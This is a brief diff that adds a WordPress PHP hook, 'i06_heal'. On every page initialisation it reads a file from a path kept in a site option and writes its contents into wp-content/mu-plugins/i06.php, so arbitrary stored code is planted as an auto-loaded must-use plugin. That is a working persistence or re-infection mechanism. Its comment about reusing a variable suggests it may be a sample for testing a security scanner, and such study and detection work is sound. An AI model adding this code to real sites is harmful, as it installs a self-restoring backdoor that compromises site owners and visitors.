@@ -1,0 +1,9 @@
+<?php
+// Read from a stored path, then the same variable is pointed at a mu-plugin before the write.
+function i06_heal() {
+    $p = get_option('i06_path');
+    $c = file_get_contents($p);
+    $p = WP_CONTENT_DIR . '/mu-plugins/i06.php';
+    file_put_contents($p, $c);
+}
+add_action('init', 'i06_heal');
